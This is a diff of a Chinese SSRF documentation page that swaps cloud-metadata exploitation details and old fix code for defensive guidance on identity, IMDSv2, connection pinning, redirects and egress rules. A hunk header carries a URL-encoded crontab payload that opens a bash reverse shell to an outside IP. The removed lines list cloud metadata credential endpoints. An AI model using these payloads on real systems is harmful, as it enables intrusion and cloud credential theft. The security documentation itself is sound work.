@@ -3,7 +3,7 @@ slug: /ssrf
 title: SSRF 服务端请求伪造
 icon: globe-icon
 sidebar_position: 15
-description: SSRF 服务端请求伪造的完整技术细节：覆盖 PHP/Java 多语言代码示例、gopher/file/dict 协议利用、云环境元数据升级为云账号接管、绕过技巧。
+description: 说明服务端请求伪造的风险，区分云元数据可达性与身份授权，并从请求目标、实际连接和出口策略验证防护。
 ---
 
 ## 漏洞介绍
@@ -328,35 +328,9 @@ a%0a%0a*/1%20*%20*%20*%20*%20bash%20-i%20>&%20/dev/tcp/103.21.140.84/6789%200>&1
 
 ## 云环境 SSRF
 
-**云环境将 SSRF 的危害从内网探测直接升级为云账号接管。** 每家主流云厂商都为运行中的实例提供元数据服务，这些服务绑定在同一个链路本地地址 `169.254.169.254` 上，实例内的任何进程均可不经鉴权地访问，目的是让应用自动获取运行环境信息。当服务器存在 SSRF 漏洞时，攻击者借助服务器自身发起的请求，即可从外部访问这个本应只对实例本身开放的接口。
+调查云上服务的异常请求时，先把三个问题分开。服务能否访问实例元数据？实例是否关联工作负载身份，相关请求是否满足元数据服务的访问条件？这一身份对哪些资源有权限？第一项成立，仍不足以认定云账号已经失陷。
 
-**三大云厂商的元数据接口各有不同，但泄露的凭据性质相同——均为可直接用于云 API 调用的临时令牌。**
-
-AWS EC2 实例通过 IMDSv1 访问元数据时无需任何请求头，攻击者只需一次 SSRF 即可取得 IAM 角色凭据：
-
-```
-http://169.254.169.254/latest/meta-data/iam/security-credentials/<role-name>
-```
-
-返回的 `AccessKeyId`、`SecretAccessKey`、`Token` 三元组可直接用于 AWS CLI，进而列举 S3 存储桶、调用 Lambda、枚举 EC2 实例等。IMDSv2 通过要求先发送 PUT 请求获取 Session Token 来阻断简单的 SSRF 利用，但若应用自身已通过 IMDSv2 获取凭据并将其缓存到可被探测的内部接口，防护仍可被绕过。
-
-GCP 的 Compute Metadata 服务要求请求必须携带 `Metadata-Flavor: Google` 头，但大量 SSRF 利用链可通过 `gopher://` 或 HTTP 请求头注入来满足这一要求：
-
-```
-http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token
-```
-
-返回的 OAuth 2.0 access token 可直接用于 GCP REST API。
-
-Azure IMDS 要求请求携带 `Metadata: true` 头，且只监听 HTTP（非 HTTPS）：
-
-```
-http://169.254.169.254/metadata/instance?api-version=2021-02-01
-```
-
-通过 `/metadata/identity/oauth2/token` 端点可取得 Managed Identity 的访问令牌，利用该令牌可访问 Azure Resource Manager、Key Vault 等服务。
-
-**云环境 SSRF 的修复须在基础修复方案之外额外封锁 `169.254.169.254` 这一地址。** 应在出口防火墙层面拒绝实例发往 `169.254.169.254` 的非自身请求，同时将云元数据地址加入 SSRF 黑名单列表，并优先升级到各云厂商强制鉴权的元数据服务版本（如 AWS IMDSv2）。
+以 EC2 为例，检查实例是否确实需要元数据服务。不需要时关闭端点，需要时按 [AWS 的实例元数据配置说明](https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/configuring-instance-metadata-service.html)要求使用 IMDSv2，并核对应用兼容性。还要收紧实例角色授权，结合资源策略和审计日志判断实际访问范围。其他云平台应按各自的身份与元数据服务配置核验。
 
 ## 绕过技巧
 
@@ -385,76 +359,12 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01
 
 若服务只需从固定合作方取回资料，客户端只提交资料编号。由服务端维护合作方与目标地址的对应关系，避免把选择网络目的地的权限交给调用者。合作方未登记或配置已过期时，暂停这次取回任务并通知负责人，不能退回到使用调用者传入的地址。在测试环境用模拟合作方核对请求记录，确认无效编号被拒绝时没有发生对外连接。
 
-  1. 既然其它协议那么危险，就**禁止非`HTTP[S]`协议的使用** （解决非HTTP[S]协议的高危害）。
-  1. 只允许`HTTP[S]`协议后还是能进行内网探测，所以需要**对被请求的URL进行白名单限制** 。
-  1. 部分请求服务（`Request Service`）会默认开启301跳转，也就是说如果是一个`HTTP[S]`的请求，也可能跳转到非`HTTP[S]`的请求上，那就绕过了第一条的限制，所以我们需要**关闭301跳转的支持** 。
+确实需要读取外部 URL 时，按[OWASP 的服务端请求防护建议](https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html)同时约束应用和网络出口。
 
-根据修复方案，我们编写了两款常见开发语言的修复例子：
-
-`PHP cURL`
-
-```php
-/**
- * Request service(Base cURL)
- *
- * @author Feei <feei@feei.cn>
- * @link   https://feei.cn/ssrf
- */
-function curl($url){
-    $ch = curl_init();
-    curl_setopt($ch, CURLOPT_URL, $url);
-    curl_setopt($ch, CURLOPT_HEADER, 0);
-    /**
-     * 1. 增加此行限制只能请求HTTP[S]的服务
-     * @link https://curl.haxx.se/libcurl/c/CURLOPT_PROTOCOLS.html
-     */
-    curl_setopt($ch, CURLOPT_PROTOCOLS, CURLPROTO_HTTP | CURLPROTO_HTTPS);  
-    /**
-     * 2. 增加此行禁止301跳转
-     * @link https://curl.haxx.se/libcurl/c/CURLOPT_FOLLOWLOCATION.html
-     */
-    curl_setopt($ch, CURLOPT_FOLLOWLOCATION, 0);  
-    curl_exec($ch);
-    curl_close($ch);
-}
-
-$url = $_GET['url'];
-/**
- * 3. 请求域名白名单
- */
- $white_list_urls = [
-     'www.wufeifei.com',
-     'www.mogujie.com'
- ]
- if (in_array(parse_url($url)['host'], $white_list_urls)){
-     echo curl($url);
- } else {
-     echo 'URL not allowed';
- }
-```
-
-`Java HttpURLConnection`
-
-```java
-/**
- * 1. 限制允许HTTP[S]协议
- */
-if(!url.getProtocol().startsWith("http"))
-    throw new Exception();
-/**
- * 3. 请求域白名单
- */
-InetAddress inetAddress = InetAddress.getByName(url.getHost());
-if(inetAddress.isAnyLocalAddress() || inetAddress.isLoopbackAddress() || inetAddress.isLinkLocalAddress())
-    throw new Exception();
-HttpURLConnection conn = (HttpURLConnection)(url.openConnection());
-/**
- * 2. 禁止301跳转
- */
-conn.setInstanceFollowRedirects(false);
-conn.connect();
-IOUtils.copy(conn.getInputStream(), out);
-```
+1. 统一解析地址，明确允许的协议、主机和端口。核对全部 IPv4、IPv6 解析结果，拒绝私网、回环、链路本地及其他未获授权的地址。解析失败或结果混有不允许的地址时，终止请求。
+2. 由受控连接器把实际连接绑定到已通过检查的地址，TLS 仍按原主机名校验证书。先单独解析一次，再让客户端按域名重新解析，检查结果就无法约束实际目的地。使用代理时，由最终建立连接的代理执行同样的限制。
+3. 默认关闭自动重定向。业务必须跟随时，每一跳重新校验目的地和连接，限制跳数。出口防火墙独立限制访问范围，应用配置出错时也不能访问内部管理服务。
+4. 在隔离的测试环境使用模拟解析器和测试服务，分别覆盖允许地址、混合地址、地址变化和跨域跳转。对照策略日志与实际连接记录，确认允许的请求能完成，被拒绝的目标没有收到连接。
 
 ## 漏洞场景
 
